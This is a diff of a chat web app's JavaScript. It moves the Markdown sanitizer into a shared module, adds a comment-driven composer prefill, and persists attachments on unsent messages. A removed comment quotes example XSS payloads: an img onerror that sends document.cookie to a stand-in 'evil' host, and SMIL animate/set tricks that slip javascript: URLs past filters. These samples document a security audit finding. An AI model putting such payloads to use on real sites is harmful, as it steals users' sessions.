@@ -9,6 +9,7 @@ import {
 } from "./chat_onboarding.js";
 import { initChatDashboard, showSuggestionFailure, updateDashboardSuggestions } from "./chat_dashboard.js";
 import { applyInlineIcons, iconEl } from "./chat_icons.js";
+import { loadFoldCommentPrefill } from "./chat_fold_comment.js";
 import {
   chatErrorCopy,
   chatErrorTone,
@@ -333,71 +334,6 @@ window.addEventListener("pagehide", () => {
 // starts at 0; the bootstrap at the foot of this file ends it.
 _journeyStart("chat_load", { at: 0 });
 
-// --- Safe Markdown rendering (security audit F3) --------------------------
-// `marked` passes raw HTML straight through and ships no sanitizer, and the
-// dashboard CSP does not restrict inline event handlers, so `marked.parse(x)`
-// assigned to innerHTML is a stored-XSS sink: a chat message body like
-//   ![x](x) <img src=x onerror=fetch('//evil/'+document.cookie)>
-// authored by a co-presence peer executes in the victim's authenticated
-// session. Route EVERY marked.parse()->innerHTML through renderMarkdownSafe(),
-// which parses into an inert <template> (images don't fetch, handlers don't
-// fire there), strips dangerous elements/attributes + unsafe URL schemes, and
-// only then returns HTML for insertion. Never assign marked.parse() output to
-// innerHTML directly again.
-const _SAFE_URL_SCHEME_RE = /^(?:https?:|mailto:|tel:|#|\/|\.\/|\.\.\/|[^:]*$)/i;
-// SMIL animation elements defeat the two checks below by deferring them to
-// runtime: both operate on the attributes an element HAS, and SMIL sets an
-// attribute it does not have. Measured against this sanitizer, all three of
-// these survive it completely intact:
-//   <a href="#x"><animate attributeName="href" values="javascript:…"></a>
-//   <a><animate attributeName="xlink:href" to="javascript:…"></a>
-//   <set attributeName="onload" to="…">
-// The scheme allowlist never sees the first two — `values`/`to` are not
-// URL-bearing attribute NAMES — and the `on*` strip never sees the third,
-// because there the handler name is an attribute VALUE. `foreignObject` is
-// HTML-in-SVG; its `<script>` and `on*` payloads are removed today, but it is
-// the standard container in these chains and has no legitimate use in a chat
-// message. None of this is reachable by an honest chart: measured on real
-// matplotlib output, a figure contains zero SMIL elements and no
-// foreignObject, so blocking them costs the chart channel nothing.
-//
-// This predates the chart work — <svg> was always allowed through — but that
-// work makes inline SVG a routine, actively-instructed output shape, and the
-// threat model is not matplotlib: a co-presence peer's message renders through
-// this same path (see the header note above), and no prompt rule binds them.
-const _DANGEROUS_TAGS = new Set([
-  "script", "iframe", "object", "embed", "link", "meta",
-  "style", "base", "form", "frame", "frameset", "template",
-  "animate", "animatetransform", "animatemotion", "set", "foreignobject",
-]);
-
-function _sanitizeFragment(root) {
-  root.querySelectorAll("*").forEach((el) => {
-    if (_DANGEROUS_TAGS.has(el.tagName.toLowerCase())) {
-      el.remove();
-      return;
-    }
-    for (const attr of Array.from(el.attributes)) {
-      const name = attr.name.toLowerCase();
-      const value = attr.value || "";
-      // Drop all inline event handlers (onerror=, onload=, onclick=, …).
-      if (name.startsWith("on")) {
-        el.removeAttribute(attr.name);
-        continue;
-      }
-      // Constrain URL-bearing attributes to safe schemes; kill srcset entirely.
-      if (name === "href" || name === "src" || name === "xlink:href") {
-        if (!_SAFE_URL_SCHEME_RE.test(value.trim())) el.removeAttribute(attr.name);
-      } else if (name === "srcset") {
-        el.removeAttribute(attr.name);
-      } else if (name === "style" && /url\s*\(|expression|javascript:/i.test(value)) {
-        el.removeAttribute(attr.name);
-      }
-    }
-  });
-  return root;
-}
-
 // ---------- SVG chart fences ----------------------------------------------
 // A chart reaches the reader as raw inline <svg> in the answer (see the
 // containment rule in chat.css). A model that has just written the SVG by
@@ -409,12 +345,12 @@ function _sanitizeFragment(root) {
 // So in an ANSWER (renderAnswerMarkdown — plans, tool results and quotes keep
 // the plain renderer) a fence whose body is one SVG document renders as that
 // document. marked emits it verbatim, exactly as it emits a raw inline <svg>,
-// and renderMarkdownSafe's sanitizer walks it afterwards: a fenced chart gets
-// no trust an unfenced one does not already have. `xml` and `html` count too
-// when the body is nothing but the document — matplotlib's file opens with an
-// XML prolog, which is what makes a model call it xml. Anything else — a
-// document still streaming in, markup with prose or wrappers around it,
-// another language — stays a code block.
+// and AgnesMarkdown.render's sanitizer (components/markdown_safe.js) walks it
+// afterwards: a fenced chart gets no trust an unfenced one does not have.
+// `xml` and `html` count too when the body is nothing but the document —
+// matplotlib's file opens with an XML prolog, which is what makes a model call
+// it xml. Anything else — a document still streaming in, markup with prose or
+// wrappers around it, another language — stays a code block.
 // ── svg fence helpers ──
 // tests/test_chat_answer_provenance_and_charts.py runs this block under node
 // with the vendored marked, so it may reach for `marked` but not the DOM.
@@ -469,17 +405,18 @@ function answerParseOptions() {
 }
 // ── end svg fence helpers ──
 
+// --- Safe Markdown rendering (security audit F3) --------------------------
+// `marked.parse(x)` assigned to innerHTML is a stored-XSS sink (a co-presence
+// peer's message renders here too). The sanitizer lives in ONE place,
+// components/markdown_safe.js (`AgnesMarkdown.render`), shared with the
+// builder pages; route EVERY marked.parse()->innerHTML through
+// renderMarkdownSafe(). Never assign marked.parse() output to innerHTML
+// directly, and never grow a second sanitizer here.
 function renderMarkdownSafe(text, parseOptions) {
-  const tpl = document.createElement("template");
-  // Parsing into a <template> is inert: no network fetches, no handler firing.
-  tpl.innerHTML = marked.parse(text || "", parseOptions);
-  _sanitizeFragment(tpl.content);
-  // AFTER the sanitizer on purpose: the icon pass builds its <svg><use>
-  // nodes itself from allowlisted names (see chat_icons.js), so it can add
-  // nothing the sanitizer would need to see — while running it earlier would
-  // let the sanitizer's attribute walk touch nodes this pass just vouched for.
-  applyInlineIcons(tpl.content);
-  return tpl.innerHTML;
+  // The icon pass runs AFTER the sanitizer on purpose (see markdown_safe.js):
+  // it builds its <svg><use> nodes itself from allowlisted names, see
+  // chat_icons.js.
+  return window.AgnesMarkdown.render(text, applyInlineIcons, parseOptions);
 }
 
 let ws = null;
@@ -1336,6 +1273,8 @@ function _syncSubjectLine(subject) {
   const link = $("chat-subject-link");
   const version = $("chat-subject-version");
   if (!line || !link || !version) return;
+  // The fold-request note rides on this line and is pinned per session.
+  _syncFoldCommentNote();
   if (!subject || subject.kind !== "artifact" || typeof subject.title !== "string") {
     line.hidden = true;
     return;
@@ -1468,16 +1407,104 @@ function _artifactsFromHistory(history) {
 //: The first question a Discuss conversation is pre-filled with.
 const ARTIFACT_STARTER_PROMPT = "Summarize this artifact and its key numbers.";
 
-/** Pre-fill — never send — the composer of a conversation opened by
- *  `/chat?artifact=`, and focus it. A GET never sends a message on the
- *  reader's behalf; the reader decides. A composer already holding text (a
- *  recovered draft) is left alone. */
-function _prefillArtifactStarter() {
+/** Pre-fill — never send — the composer of the conversation `sessionId`
+ *  opened by `/chat?artifact=`, and focus it. A GET never sends a message on
+ *  the reader's behalf; the reader decides. A composer already holding text
+ *  (a recovered draft) is left alone.
+ *
+ *  `sessionId` is the session `newChat` created — captured before its first
+ *  await, and what it resolves with. `newChat` goes on to await the agent
+ *  list and a sidebar refresh AFTER the session is open, and the reader can
+ *  click another conversation meanwhile; reading `currentChatId` here would
+ *  then name THAT one, and the starter (and the request below) would land
+ *  in a conversation about something else. If the created session is no
+ *  longer current, nothing is touched.
+ *
+ *  With `&comment=<thread id>` (the detail page's "Incorporate into a new
+ *  version" on an open comment, #2983) the prefill is that request instead,
+ *  built by chat_fold_comment.js from the comment it fetches as the current
+ *  user — the URL never carries the text. The starter goes in first so the
+ *  page is never blank while the comment loads; the request replaces it
+ *  only if the person has not typed meanwhile — counted from the moment the
+ *  starter went in (`_composerInputGen`), because the text alone cannot
+ *  tell an untouched starter from a draft edited and undone back to the
+ *  same words. A comment that cannot be read yields no request, and the
+ *  starter simply stays. */
+function _prefillArtifactStarter(artifactRef, commentId, sessionId, inputGenAtStart) {
+  if (!sessionId || currentChatId !== sessionId) return;
+  // `newChat` awaited the agent list and a sidebar refresh with the
+  // composer live: a conversation that already has a turn, a send in
+  // flight, or a composer touched since `newChat` started (its input
+  // generation moved past `inputGenAtStart`, captured before the call) is
+  // the person's — nothing is pre-filled over it.
+  if (_sessionHasTurns || _turnInFlight) return;
+  if (Number.isInteger(inputGenAtStart) && _composerInputGen !== inputGenAtStart) return;
   const ta = $("chat-input");
   if (!ta || ta.value.trim()) return;
   _setComposerText(ta, ARTIFACT_STARTER_PROMPT);
   autosizeComposer();
   ta.focus();
+  if (!commentId) return;
+  const untouched = _composerInputGen;
+  loadFoldCommentPrefill(artifactRef, commentId).then((fold) => {
+    // Still the conversation the request was asked for, still untouched,
+    // still not under way.
+    if (!fold || currentChatId !== sessionId) return;
+    if (_sessionHasTurns || _turnInFlight) return;
+    if (_composerInputGen !== untouched) return;
+    if (ta.value.trim() !== ARTIFACT_STARTER_PROMPT) return;
+    _setComposerText(ta, fold.text);
+    autosizeComposer();
+    ta.focus();
+    _setFoldCommentNote(sessionId, fold.label, fold.text);
+  });
+}
+
+//: Which comment the fold request in the composer is about — `{chatId,
+//: label, text}` — for the reader's eyes only. The label is a commenter's
+//: text: it is shown as a text-only note in the "Discussing:" line and is
+//: never part of the request itself (chat_fold_comment.js explains why).
+//: `text` is the request as pre-filled: the note describes THAT text, and
+//: lives exactly as long as the composer still holds it.
+let _foldCommentNote = null;
+
+function _setFoldCommentNote(chatId, label, text) {
+  _foldCommentNote =
+    chatId && typeof label === "string" && label && typeof text === "string" && text
+      ? { chatId, label, text: text.trim(), inputGen: _composerInputGen }
+      : null;
+  _syncFoldCommentNote();
+}
+
+/** Draw the note — or drop it for good. It is kept only while the
+ *  conversation it was pinned to is still current, the person has not typed
+ *  in the composer since the request was pre-filled (`inputGen`, the
+ *  composer's input-event count when the note was set — an edit undone back
+ *  to the same words is still their text now), AND the composer holds the
+ *  pre-filled request verbatim (a programmatic replacement fires no input
+ *  event). Once the request is sent (the composer is emptied), edited,
+ *  replaced, or another conversation is opened, the note is gone and does
+ *  not come back. Called from every path that changes the composer's text
+ *  or the open session. textContent only. */
+function _syncFoldCommentNote() {
+  const note = $("chat-subject-comment");
+  const pinned = _foldCommentNote;
+  if (!pinned) {
+    if (note) note.textContent = "";
+    return;
+  }
+  const ta = $("chat-input");
+  const typed = _composerInputGen !== pinned.inputGen;
+  const holdsRequest = !!ta && ta.value.trim() === pinned.text;
+  if (pinned.chatId !== currentChatId || typed || !holdsRequest) {
+    _foldCommentNote = null;
+    if (note) note.textContent = "";
+    return;
+  }
+  if (!note) return;
+  let label = pinned.label.trim();
+  if (label.length > SUBJECT_TITLE_MAX) label = label.slice(0, SUBJECT_TITLE_MAX - 1) + "…";
+  note.textContent = `· incorporating comment “${label}”`;
 }
 
 // ---------- Mermaid diagrams ----------------------------------------------
@@ -1485,8 +1512,8 @@ function _prefillArtifactStarter() {
 //
 // 1. It must NOT go through renderMarkdownSafe. Mermaid's output carries a
 //    <style> block that every one of its class-based colours depends on, and
-//    `style` is in _DANGEROUS_TAGS — sanitizing mermaid's SVG would strip its
-//    appearance and leave a grey skeleton. So the fence survives sanitization
+//    `style` is in _DANGEROUS_TAGS (markdown_safe.js) — sanitizing mermaid's
+//    SVG would strip its appearance and leave a grey skeleton. So the fence survives sanitization
 //    as an ordinary code block (inert text), and only afterwards do we hand
 //    the SOURCE to mermaid and insert what it returns. The untrusted thing is
 //    the diagram source; `securityLevel: 'strict'` is mermaid's own answer to
@@ -2759,6 +2786,12 @@ function renderFactsScopeLine(bubble) {
 //: suggestion.
 let _composerSeed = null;
 
+//: How many `input` events the composer has seen — bumped by its listener,
+//: never by a programmatic assignment. A deferred prefill compares it with
+//: the value it captured to learn whether the person typed meanwhile,
+//: which the text alone cannot say (edit, undo: same words, but theirs).
+let _composerInputGen = 0;
+
 /** Replace the composer's text programmatically — history recall, a slash
  *  pick, a landing starter. None of these came from a suggestion chip, so
  *  whatever seed the composer held is dropped: sending the recalled prompt
@@ -2768,6 +2801,8 @@ function _setComposerText(ta, value) {
   if (_composerHeld) return;
   ta.value = value;
   _composerSeed = null;
+  // A fold request replaced by anything else takes its note with it.
+  _syncFoldCommentNote();
 }
 
 //: True while a submit is waiting for an existing conversation's socket to come
@@ -3677,6 +3712,24 @@ function _takeArtifactIdFromUrl() {
     const id = url.searchParams.get("artifact");
     if (!id) return null;
     url.searchParams.delete("artifact");
+    window.history.replaceState({}, "", url.toString());
+    return id;
+  } catch (_) {
+    return null;
+  }
+}
+
+/** `&comment=<thread id>` next to `?artifact=` — the detail page's
+ * "Incorporate into a new version" on an open comment (#2983). Only the ID is
+ * read; the request it pre-fills is built from the comment the page fetches
+ * (chat_fold_comment.js), never from anything else in the URL. Consumed and
+ * stripped the same way as `?artifact=`, so a reload never re-seeds it. */
+function _takeFoldCommentIdFromUrl() {
+  try {
+    const url = new URL(window.location.href);
+    const id = url.searchParams.get("comment");
+    if (!id) return null;
+    url.searchParams.delete("comment");
     window.history.replaceState({}, "", url.toString());
     return id;
   } catch (_) {
@@ -4956,6 +5009,10 @@ async function newChat(agentSlug, artifactId) {
   } catch (err) {
     console.warn("chat: sidebar refresh failed after opening new session", err);
   }
+  // The session this call created — NOT `currentChatId`, which the reader
+  // may have re-pointed during the two awaits above. A caller that wants to
+  // act on the new conversation (the `/chat?artifact=` prefill) pins to this.
+  return created.id;
 }
 
 /** A chat_id for an upload that may fire before any session exists (paste,
@@ -7302,12 +7359,21 @@ function _persistPendingSubmits(chatId) {
       unsent: !!p.unsent,
       ...(p.refused ? { refused: true } : {}),
       ...(Array.isArray(p.artifacts) && p.artifacts.length ? { artifacts: p.artifacts } : {}),
+      ...(_persistableAttachments(p.attachments).length ? { attachments: _persistableAttachments(p.attachments) } : {}),
     }));
     if (rows.length) sessionStorage.setItem(key, JSON.stringify(rows));
     else sessionStorage.removeItem(key);
   } catch (_) {
     /* storage unavailable (private browsing, quota) — the tracker still works for this page's life */
   }
+}
+
+/** The files a row can carry across a refresh: the ones that finished
+ *  uploading (a path in the workspace). */
+function _persistableAttachments(items) {
+  return (Array.isArray(items) ? items : [])
+    .filter((a) => a && a.status === "ready" && a.path)
+    .map((a) => ({ uploadName: a.uploadName, path: a.path, kind: a.kind }));
 }
 
 function _rehydratePendingSubmits(chatId) {
@@ -7330,6 +7396,7 @@ function _rehydratePendingSubmits(chatId) {
       unsent: !!r.unsent,
       ...(r.refused ? { refused: true } : {}),
       ...(Array.isArray(r.artifacts) && r.artifacts.length ? { artifacts: r.artifacts } : {}),
+      ...(Array.isArray(r.attachments) && r.attachments.length ? { attachments: r.attachments.map((a) => ({ ...a, status: "ready" })) } : {}),
     });
   }
 }
@@ -7422,8 +7489,13 @@ function _markUnsent(id, p) {
     // Disabled at once: the send takes an await or two, and a double-click
     // is faster than that.
     resend.disabled = true;
-    if (p.refused) _restoreRefusedSubmit(id);
-    else void _resendUnsentSubmit(id);
+    if (p.refused) {
+      // A Restore that could not go through (the chips or files would not
+      // fit beside the staged ones) leaves the row, and the button, in play.
+      if (!_restoreRefusedSubmit(id)) resend.disabled = false;
+    } else {
+      void _resendUnsentSubmit(id);
+    }
   });
   const discard = document.createElement("button");
   discard.type = "button";
@@ -7551,6 +7623,7 @@ async function _resendUnsentSubmit(id) {
   }
   _unmarkUnsent(p);
   if (Array.isArray(p.artifacts) && p.artifacts.length) _resendArtifacts.set(id, p.artifacts);
+  if (Array.isArray(p.attachments) && p.attachments.length) _resendAttachments.set(id, p.attachments);
   await submitUserMessage(p.text, { echo: false, submitId: id, el: p.el, keepComposer: true });
   if (_pendingUndeliveredSubmits.get(id) === p) _markUnsent(id, p);
 }
@@ -9717,7 +9790,7 @@ function _renderFactClaimsPreview(result) {
     meta.appendChild(docSpan);
 
     const sourceUrl = claim && claim.document && claim.document.source_url;
-    if (sourceUrl && _SAFE_URL_SCHEME_RE.test(String(sourceUrl).trim())) {
+    if (sourceUrl && window.AgnesMarkdown.isSafeUrl(sourceUrl)) {
       const link = document.createElement("a");
       link.className = "cloud-chat-fact-claim-source";
       link.href = sourceUrl;
@@ -10501,7 +10574,10 @@ export function fillComposer(text, opts) {
   const el = $("chat-input");
   // A held composer's text is the message waiting to go out (TEAG-205).
   if (!el || _composerHeld) return;
-  el.value = text;
+  // Through the one setter every programmatic assignment uses: it drops a
+  // chip seed the reader did not send and the fold-request note, which
+  // otherwise kept describing a request this text has just replaced.
+  _setComposerText(el, text);
   autosizeComposer();
   el.focus();
   // `select` is the span of a starter's blank — "…in [period]" — so the next
@@ -10706,20 +10782,36 @@ async function submitUserMessage(text, { echo = true, submitId: givenId = null, 
   // a chip or a starter would otherwise start a second submit beside it.
   if (_composerHeld && !keepComposer) return;
   const submitId = givenId || _newSubmitId();
+  const picker = window.ChatArtifactPicker || null;
+  // Over the artifact cap (a restore that must not drop anything can take the
+  // picker there): the send waits until the reader removes some — said on
+  // the strip and here; the server's cap stays the backstop.
+  if (!keepComposer && _refuseOverCapArtifacts(picker)) return;
   // Attachments pasted into the composer (§5b) ride along with this turn. They
   // are TAKEN synchronously — the chips clear with the text, in the same tick,
   // so the composer empties as one thing — and settled further down, once the
   // socket is up, because by then a paste from a few seconds ago has almost
   // always finished uploading and the wait costs nothing.
-  const pendingAttachments = !keepComposer && ChatAttachments.count() ? ChatAttachments.take() : [];
+  // A resend hands its own row's files back in (`_resendUnsentSubmit`), as
+  // it does its chips — so a refusal of the resent message can still hand
+  // them back to the strip as chips.
+  const pendingAttachments = _resendAttachments.get(submitId) || (!keepComposer && ChatAttachments.count() ? ChatAttachments.take() : []);
+  _resendAttachments.delete(submitId);
   // Artifacts staged from "+ → Artifact" (#2983 PR D) go the same way: taken
   // with the text, sent as `artifacts: [{ref}]` on the frame, and put back
   // by every path below that never sends. A resend hands its own back in.
-  const picker = window.ChatArtifactPicker || null;
   const pendingArtifacts = _resendArtifacts.get(submitId) || (!keepComposer && picker && picker.count() ? picker.take() : []);
   _resendArtifacts.delete(submitId);
   const _restoreArtifacts = () => {
-    if (picker && pendingArtifacts.length) picker.restore(pendingArtifacts);
+    // Back to the picker on exactly the paths that put the FILES back into
+    // the strip — an ordinary submit's chips came from there. A RESEND's
+    // chips are its not-sent row's own and stay there (#3028): put into the
+    // composer they rode along with the next, unrelated message as well.
+    // Never dropped: there is no row to keep them on, so chips the reader
+    // staged during the wait do not evict them — the picker goes over the
+    // cap, says so, and the send waits (`_refuseOverCapArtifacts`).
+    if (keepComposer || !picker || !pendingArtifacts.length) return;
+    picker.restore(pendingArtifacts, { overCap: true });
   };
   // A screenshot with no words is a complete message ("what is this?" is
   // implied by sending it) — so is a document ("read this") — so an empty box
@@ -10777,6 +10869,8 @@ async function submitUserMessage(text, { echo = true, submitId: givenId = null, 
     // The box is empty but the message has not left the tab yet: keep the
     // draft until the socket settles, so a reload in that window loses nothing.
     _saveComposerDraft(text);
+    // A sent fold request is done with: its note goes with it.
+    _syncFoldCommentNote();
   }
   //    Part of that same synchronous feedback: if the newcomer coach-mark is
   //    up over this composer, take it down now. It sits BEFORE the socket
@@ -10823,7 +10917,9 @@ async function submitUserMessage(text, { echo = true, submitId: givenId = null, 
       // the text was not written for it, so nothing is sent — it stays in the
       // composer, unlocked, with what was attached, for the reader to decide.
       _releaseComposer(ta, null);
-      ChatAttachments.restore(pendingAttachments);
+      // Only what was TAKEN from the composer goes back: a resend's files and
+      // chips came from its not-sent row, which still owns them.
+      if (!keepComposer) ChatAttachments.restore(pendingAttachments);
       _restoreArtifacts();
       return;
     }
@@ -10892,7 +10988,11 @@ async function submitUserMessage(text, { echo = true, submitId: givenId = null, 
     }
     // Same reasoning for what was attached: the turn never started, so the
     // screenshot belongs to the retry, not to the void.
-    ChatAttachments.restore(pendingAttachments);
+    // Only what was TAKEN from the composer goes back: a resend's files and
+    // chips came from its not-sent row (`_resendAttachments`,
+    // `_resendArtifacts`), which still owns them — put on the strip they
+    // rode along with the next, unrelated message while the row kept them.
+    if (!keepComposer) ChatAttachments.restore(pendingAttachments);
     _restoreArtifacts();
     // The turn never started, so nothing is settled — hand the empty state
     // back with the dashboard. Otherwise a chat backend that is down strands
@@ -11139,6 +11239,7 @@ async function submitUserMessage(text, { echo = true, submitId: givenId = null, 
   _pendingUndeliveredSubmits.set(submitId, { chatId: submitChatId, text, el: echoedBubble, afterMessageId });
   _persistPendingSubmits(submitChatId);
   _attachSubmitArtifacts(submitId, pendingArtifacts);
+  _attachSubmitAttachments(submitId, pendingAttachments);
 }
 
 /** Artifacts a resend hands back to `submitUserMessage`, keyed by the
@@ -11146,6 +11247,21 @@ async function submitUserMessage(text, { echo = true, submitId: givenId = null, 
  *  of the submit. A handoff rather than an option so the signature every
  *  pinned caller uses stays what it is. */
 const _resendArtifacts = new Map();
+
+/** The files a resend hands back the same way: a not-sent row owns the
+ *  files it was sent with, and its Resend is what sends them again — so a
+ *  refusal of the resent message still finds them on the new entry. */
+const _resendAttachments = new Map();
+
+/** The send is refused client-side while the picker holds more chips than
+ *  the cap — only a restore that must not drop anything puts it there.
+ *  True when refused (the strip's own sentence is toasted); the server's
+ *  cap stays the backstop. */
+function _refuseOverCapArtifacts(picker) {
+  if (!picker || typeof picker.overCap !== "function" || !picker.overCap()) return false;
+  showToast(picker.overCapLabel(), "warn");
+  return true;
+}
 
 /** Record the chips a tracked submit carried, so a take-back can re-stage
  *  them and a resend can send them again. */
@@ -11155,6 +11271,18 @@ function _attachSubmitArtifacts(submitId, artifacts) {
   p.artifacts = artifacts;
   // Saved with the tracker: a Resend after a refresh sends them again
   // (review P2 — an artifact-only message used to vanish).
+  _persistPendingSubmits(p.chatId);
+}
+
+/** Record the files a tracked submit carried (the ones that did not fail
+ *  to upload), so a refused message's Restore can hand them back to the
+ *  attachment strip as chips and a refresh keeps the ready ones
+ *  (`_persistPendingSubmits`). */
+function _attachSubmitAttachments(submitId, attachments) {
+  const p = _pendingUndeliveredSubmits.get(submitId);
+  const files = (Array.isArray(attachments) ? attachments : []).filter((a) => a && a.status !== "failed");
+  if (!p || !files.length) return;
+  p.attachments = files;
   _persistPendingSubmits(p.chatId);
 }
 
@@ -11216,61 +11344,77 @@ function _decorateArtifactChips(el, items) {
 
 /** A submit the server refused for its artifacts (`artifact_not_found`,
  *  `artifacts_invalid` — an `error` frame naming the submit, `persisted:
- *  false`): the message never became a row, so its bubble comes down, the
- *  text goes back into the composer and its chips are staged again, so the
- *  reader can drop the one they cannot read and send once more. The note the
- *  generic error path renders right after says why. */
+ *  false`): the message never became a row. The entry STAYS in the tracker,
+ *  flagged, drawn as "Not sent" with Restore and Discard — whatever the
+ *  composer holds. Nothing moves into the composer on its own: text put back
+ *  there merged with a draft typed since, chips put back there evicted the
+ *  reader's newer picks under the cap, and a one-time note offering them
+ *  back was retired by the next user bubble — three ways the message was lost.
+ *  The row owns the message — its text, its artifact chips and its uploaded
+ *  files — durable across a reload, spared by the nack that follows the
+ *  error frame (`_settlePendingSubmit`), and the reader's to settle: Restore
+ *  (`_restoreRefusedSubmit`) is the only way its content enters the
+ *  composer. The note the generic error path renders right after says why
+ *  it was refused. */
 function _takeBackRefusedArtifacts(chatId, clientMsgId) {
   if (!clientMsgId || chatId !== currentChatId) return false;
   const p = _pendingUndeliveredSubmits.get(clientMsgId);
   if (!p) return false;
-  const ta = $("chat-input");
-  const draft = ta ? ta.value : "";
-  if (draft.trim() && draft.trim() !== String(p.text || "").trim()) {
-    // The reader is already on their next message: keep it (review P2),
-    // and keep the refused one somewhere a later send cannot retire. A
-    // one-time note action used to offer it back — but the next user bubble
-    // withdraws every note action, and with the entry already deleted the
-    // message and its chips were gone for good (Devin on #3021, round 2).
-    // So the entry STAYS in the tracker, flagged, drawn as "Not sent" with
-    // Restore and Discard like any other unsent submit — durable across a
-    // reload, and the reader's to settle: the nack that follows the error
-    // frame leaves it alone (`_settlePendingSubmit`).
-    p.refused = true;
-    _markUnsent(clientMsgId, p);
-    return true;
-  }
-  _pendingUndeliveredSubmits.delete(clientMsgId);
-  _persistPendingSubmits(p.chatId);
-  if (p.el && p.el.isConnected) p.el.remove();
-  _restoreRefusedInto(ta, p);
+  p.refused = true;
+  _markUnsent(clientMsgId, p);
   return true;
 }
 
-/** The refused submit back where it can be edited and sent again: its text
- *  into the composer — never over a draft typed since: appended after it,
- *  on its own paragraph, so nothing the reader wrote is lost either way —
- *  and its chips re-staged. */
-function _restoreRefusedInto(ta, p) {
-  if (ta && p.text) {
-    ta.value = ta.value.trim() ? ta.value.replace(/\s+$/, "") + "\n\n" + p.text : p.text;
-    autosizeComposer();
-  }
-  const picker = window.ChatArtifactPicker;
-  if (picker && Array.isArray(p.artifacts) && p.artifacts.length) picker.restore(p.artifacts);
-}
-
-/** Restore on a kept refused submit's "Not sent" row (and what a Resend on
- *  one does instead of sending — the same unreadable reference would only
- *  be refused again): out of the tracker, its bubble down, its text and
- *  chips back into the composer. */
+/** Restore on a refused submit's "Not sent" row (and what a Resend on one
+ *  does instead of sending — the same unreadable reference would only be
+ *  refused again): out of the tracker, its bubble down, its text into the
+ *  composer — never over a draft typed since: appended after it, on its own
+ *  paragraph — its chips staged, and its uploaded files back in the
+ *  attachment strip as chips with their lines taken out of the text
+ *  (`ChatAttachments.stripLines`, the inverse of `composeText`). ALL OR
+ *  NOTHING: when the row's chips or files would not fit beside what is
+ *  staged, nothing moves (no chip is dropped from either side), the row
+ *  stays and says what to do. True when restored. */
 function _restoreRefusedSubmit(id) {
   const p = _pendingUndeliveredSubmits.get(id);
-  if (!p || !p.refused || p.chatId !== currentChatId) return;
+  if (!p || !p.refused || p.chatId !== currentChatId) return false;
+  const picker = window.ChatArtifactPicker || null;
+  const arts = Array.isArray(p.artifacts) ? p.artifacts : [];
+  const files = (Array.isArray(p.attachments) ? p.attachments : []).filter((f) => f && f.status === "ready" && f.path);
+  if (picker && arts.length && !picker.canStage(arts)) {
+    _noteOnUnsentRow(p.el, "Remove some attached artifacts first.");
+    return false;
+  }
+  if (files.length && !ChatAttachments.canAdd(files.length)) {
+    _noteOnUnsentRow(p.el, "Remove some attached files first.");
+    return false;
+  }
   _pendingUndeliveredSubmits.delete(id);
   _persistPendingSubmits(p.chatId);
   if (p.el && p.el.isConnected) p.el.remove();
-  _restoreRefusedInto($("chat-input"), p);
+  const ta = $("chat-input");
+  const text = files.length ? ChatAttachments.stripLines(p.text, files) : p.text;
+  if (ta && text) {
+    ta.value = ta.value.trim() ? ta.value.replace(/\s+$/, "") + "\n\n" + text : text;
+    autosizeComposer();
+  }
+  for (const f of files) ChatAttachments.addUploaded({ uploadName: f.uploadName, path: f.path, kind: f.kind });
+  if (picker && arts.length) picker.restore(arts);
+  return true;
+}
+
+/** One short sentence on a "Not sent" row (replacing the last one), for a
+ *  Restore that could not go through. */
+function _noteOnUnsentRow(el, text) {
+  const row = el && el.isConnected ? el.querySelector(".msg-unsent") : null;
+  if (!row) return;
+  let note = row.querySelector(".msg-unsent__note");
+  if (!note) {
+    note = document.createElement("span");
+    note.className = "msg-unsent__note";
+    row.appendChild(note);
+  }
+  note.textContent = text;
 }
 
 /** Publish the composer's REAL height as `--chat-composer-h` on the shell.
@@ -11482,6 +11626,7 @@ $("chat-input").addEventListener("keydown", (e) => {
   }
 });
 $("chat-input").addEventListener("input", () => {
+  _composerInputGen += 1;
   // A composer emptied by hand no longer holds a suggestion: whatever the
   // reader types next is theirs, not an edit of a chip (spec 2026-09-16 §1.1).
   if (_composerSeed && !$("chat-input").value.trim()) _composerSeed = null;
@@ -11492,6 +11637,8 @@ $("chat-input").addEventListener("input", () => {
   _historyBrowsing = false;
   autosizeComposer();
   _onSlashInputChanged();
+  // An edited fold request is the reader's own text now; drop its note.
+  _syncFoldCommentNote();
 });
 
 // ---------- Slash menu (skills/commands) ----------------------------------
@@ -12111,13 +12258,31 @@ const ChatAttachments = (() => {
    *  and a hidden instruction bolted onto their message is exactly the thing
    *  that makes an answer look like it came from nowhere.
    */
+  /** The one line that names an attached file to the agent. */
+  function _lineFor(f) {
+    return f.kind === "image"
+      ? `[Attached image: ${f.path} — open it with the Read tool before answering.]`
+      : `[Attached file: ${f.path} — read it from your working directory before answering.]`;
+  }
+
   function composeText(text, files) {
-    const lines = files.map((f) =>
-      f.kind === "image"
-        ? `[Attached image: ${f.path} — open it with the Read tool before answering.]`
-        : `[Attached file: ${f.path} — read it from your working directory before answering.]`
-    );
-    return [String(text || "").trim(), lines.join("\n")].filter(Boolean).join("\n\n");
+    const given = String(text || "");
+    // A Resend of a not-sent row whose text is already the composed one
+    // hands its files in again: a line the text carries is not added twice.
+    const lines = files.map(_lineFor).filter((line) => !given.includes(line));
+    return [given.trim(), lines.join("\n")].filter(Boolean).join("\n\n");
+  }
+
+  /** The inverse of `composeText`: the text without the lines naming
+   *  `files`, blank runs collapsed — what Restore puts back into the
+   *  composer when a refused message's files go back to the strip as chips
+   *  (#3028). Pure. */
+  function stripLines(text, files) {
+    const drop = new Set((files || []).filter((f) => f && f.path).map(_lineFor));
+    const kept = String(text || "")
+      .split("\n")
+      .filter((line) => !drop.has(line.trim()));
+    return kept.join("\n").replace(/\n{3,}/g, "\n\n").trim();
   }
 
   /** Every FILE on a clipboard/drag payload.
@@ -12359,6 +12524,12 @@ const ChatAttachments = (() => {
 
   function count() {
     return _items.length;
+  }
+
+  /** Whether `n` more chips fit under the cap — asked before a Restore
+   *  re-adds a refused message's files, so it is all or nothing. */
+  function canAdd(n) {
+    return _items.length + n <= MAX_ITEMS;
   }
 
   /** Hand the pending items to a send and clear the strip in the same tick —
@@ -12725,6 +12896,8 @@ const ChatAttachments = (() => {
     add,
     addUploaded,
     count,
+    canAdd,
+    stripLines,
     take,
     restore,
     settle,
@@ -12739,7 +12912,7 @@ const ChatAttachments = (() => {
     // Exposed for tests (tests/test_chat_paste_attachments_ui.py runs these
     // under node against the shipped source).
     _pure: {
-    safeUploadName, kindFor, composeText, filesFromTransfer, stampFor,
+    safeUploadName, kindFor, composeText, stripLines, filesFromTransfer, stampFor,
     dragHasFiles: _dragHasFiles, urlFromTransfer,
   },
   };
